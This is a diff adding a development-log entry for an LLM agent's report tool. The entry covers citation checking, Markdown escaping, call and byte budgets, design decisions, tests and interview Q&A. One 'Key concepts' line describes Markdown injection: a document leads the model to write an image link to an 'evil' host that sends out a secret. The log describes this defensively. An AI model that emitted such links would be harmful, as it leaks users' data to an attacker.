@@ -4235,3 +4235,128 @@ in the history, and each message in the history has `"steps": null`. Nothing was
   every reader for a type check. So the agent got its own `AgentDone`, and `ChatDone` stayed as it was.
 - **The notes of 8.1c showed arguments of the model.** A made-up field name, the words that a web query
   was refused for, and the query itself. All three are gone from the notes now.
+
+## 2026-12-19 — Phase 8.1e: The report tool
+
+**Built:** The agent has a fourth tool, `generate_report`. The model hands in a list of findings, each
+with the numbers of its sources. Our code checks the numbers, makes the text plain, and writes the
+report in Markdown. The report is the answer of the run. Nothing was added to the normal chat.
+
+**Files:**
+- New: `backend/src/app/services/agent/report_tool.py`, `tests/test_agent_report.py`.
+- Changed: `services/agent/tools.py`, `services/agent/service.py`, `services/agent/run.py`,
+  `services/agent/document_tools.py`, `services/agent/web_tool.py`, `services/citations.py`,
+  `llm/prompts.py` (`agent@2`), `schemas/chat.py`, `services/chat.py`, `services/chat_history.py`, `main.py`.
+- Tests changed: `test_agent_service.py`, `test_agent_document_tools.py`, `test_chat_routes.py`,
+  `test_citations.py`, `test_main.py`, `integration/test_chat_agent.py`, `integration/test_chat_history.py`.
+
+**How it works:**
+1. The user asks for a report. The model first searches, as for every question.
+2. Then it calls `generate_report({"findings": ["The notice period is three months [1]."],
+   "missing": ["The date of the contract"]})`. These arguments are the whole report of the model.
+3. `GenerateReport.run()` goes through the findings. `split_citations()` takes every `[n]` out and keeps
+   the numbers that a tool result of this run really gave. A finding without such a number is left out
+   and counted. `plain()` turns the rest into one line of plain text.
+4. `render_report()` writes the document: the heading, the question, the findings with their numbers, the
+   points that no source answers, the list of the cited sources, and "About this report".
+5. The outcome has `final=FinalAnswer(text, cited)`. The loop sees it and ends: no model call follows.
+   `AgentAnswer.report` is true, and the API says so in `done` and in the history.
+
+**What the model cannot do:** write a heading, a link, an image or HTML. Name a source: the list is
+written from `run.sources`. Give the report a title or a file name: the tool has no such argument. Hide
+a gap: "About this report" is counted by the run (`not_read`, `failed_steps`, statements left out).
+
+**The limits, unchanged:**
+- **Model calls:** the report costs no call of its own. The call in which the model hands in the
+  findings is the report call, and it is one of the five.
+- **The last call** offered no tools before. Now it offers the tools that end the run, which is only
+  `generate_report`. So a report is possible even when no step is left. Whatever the model does there,
+  the run ends: it answers, or it hands in a report.
+- **Context:** the room of a result now also leaves room for the description of the report tool in the
+  last call. `check_context()` still refuses every call above 16,384 bytes.
+- **Cost and time:** the report call is paid like every step or like the answer, with the same
+  reservation. Writing the Markdown is plain Python and takes no time worth counting.
+- **One report per run:** a report that works ends the run, and `max_per_run` is 1.
+
+**Numbers from the code, for three documents (not from a bill):** the rules have 2,313 bytes (1,870
+before), the report tool 851. A first call is 4,952 bytes (3,658 before). A first result may use 12,808
+bytes (14,102 before), and at most 11,308 if another step should follow (12,602 before). So every run
+of the agent has about 1,300 bytes less room for evidence. That is the price of the fourth tool.
+
+**Key concepts:**
+- **Function calling for structured output:** a tool does not have to do something in the world. Its
+  arguments are a form with a schema. The model fills in the form, and code decides what to do with it.
+- **Constrained generation by construction:** the model never writes the dangerous parts, so there is
+  nothing to filter out of them. Headings, links and the source list come from code.
+- **Markdown injection:** a document can make the model write `![x](https://evil/?d=secret)`. A viewer
+  that shows it loads the address, and the secret is gone. So every `[`, `]`, `<`, `>` and backtick gets a
+  backslash, and addresses are replaced by "(link removed)".
+- **Terminal tool:** a tool whose call ends the loop. Other agents often have one too, with a name
+  like "finish" or "final answer".
+- **Escaping, not removing:** `<script>` stays readable as text, because `\<` shows `<`. Removing would
+  change what a finding says. Only addresses and unseen characters are removed.
+
+**Decisions:**
+- **The findings are arguments of the call. No second model call writes the report.** Rejected: the plan
+  of 8.1 ("one model call over the sources gathered so far", with `title` and `topic`). That call would
+  write free Markdown, which must be filtered afterwards, and it would have to leave the money of the
+  answer untouched. With a full context that is $0.0048 reserved on top of $0.0048 kept. That leaves
+  $0.0004 of the $0.01 for everything before it, so a report after two searches would often be refused.
+- **No `title` and no `topic`.** A title is text of the model that nothing can check. The heading is the
+  user's own question.
+- **A bad finding is left out, a report without any good one is refused.** The same rule as for a normal
+  answer: text without a source is not shown. Rejected: refusing the whole report for one bad finding.
+  The model would need another call, and a run has five.
+- **No column for "this is a report".** The history looks for a `generate_report` step that worked.
+- **No download endpoint.** As planned, the browser builds the file from the saved text (8.1f).
+
+**Not built:** a model-written summary paragraph, sections, or tables. A report is a list of findings.
+Real runs (8.1g) should show if that is enough before more is added.
+
+**For 8.1f (the browser):** a message with `report: true` is Markdown. Show it with a renderer that does
+not allow raw HTML, or as plain text. The download is a `Blob` of the saved text, type
+`text/markdown`, with a file name that the browser makes itself. The web addresses in "Sources" are
+real links to pages that the search returned, so they need `rel="noopener noreferrer"`. A Markdown
+library would be a new dependency: ask first.
+
+**Commands:**
+```
+cd backend
+uv run ruff check . && uv run ruff format --check . && uv run mypy
+uv run pytest tests/test_agent_report.py tests/test_agent_service.py tests/test_citations.py
+uv run pytest -m integration tests/integration/test_chat_agent.py tests/integration/test_chat_history.py
+```
+
+**Verified:** ruff, ruff format and mypy (187 files) are clean. 881 unit tests in 21 files and 123
+integration tests in 7 files passed. The complete unit suite, the other integration tests and the
+frontend were not run. No call to OpenAI or Tavily was made, llama-server was not started, and the
+database has no new migration.
+
+**Not verified, needs a paid call (8.1g):** that gpt-6-luna calls `generate_report` when a report is
+asked for, and only then. That it accepts a last call which offers one tool. That 700 output tokens
+are enough for a report: if the arguments are cut off, they are not valid JSON and the report is lost.
+
+**What changed outside of reports:** the prompt is `agent@2`. The last call of every agent run now
+offers `generate_report`. Each message in the history has `"report": false`. The normal chat method
+`ChatService.answer()` and its events are unchanged.
+
+**Interview Q&A:**
+1. *How do you stop an LLM from inventing citations in a report?* It cannot write the citation into the
+   document at all. It hands in numbers, code checks each against the sources that this run really
+   read, and code writes the source list. A number that was never given is dropped with its sentence.
+2. *Why is the report a tool and not a prompt?* A tool has a JSON schema, so the output has a fixed
+   shape that code can check piece by piece. Free text would have to be parsed and filtered, and a
+   filter can miss something. Here the unsafe parts are never written by the model.
+3. *What can your check not do?* It proves that the source exists and was read in this run. It does
+   not prove that the source says what the finding says. The report tells the reader exactly that.
+
+**Gotchas:**
+- **A reply order in a test hid behind a real rule.** After a search that fills the context, tools are
+  not offered again. Two tests gave the fake model a second search as its next reply, so the last call
+  got a search, which is never carried out there.
+- **`!` got a backslash in the first version,** so "Stop!" became `Stop\!` in the saved text. It only
+  does something in front of `[`, which is escaped anyway.
+- **A result cannot fill its room to the byte.** The fit check counts every source number with three
+  digits. With the number 1 it leaves 2 bytes free.
+- **Numbers that only look like citations.** `[ 7 ]` or `[1-3]` are no citations for the filter, so
+  they would have stayed in the text and looked checked. They are taken out too.
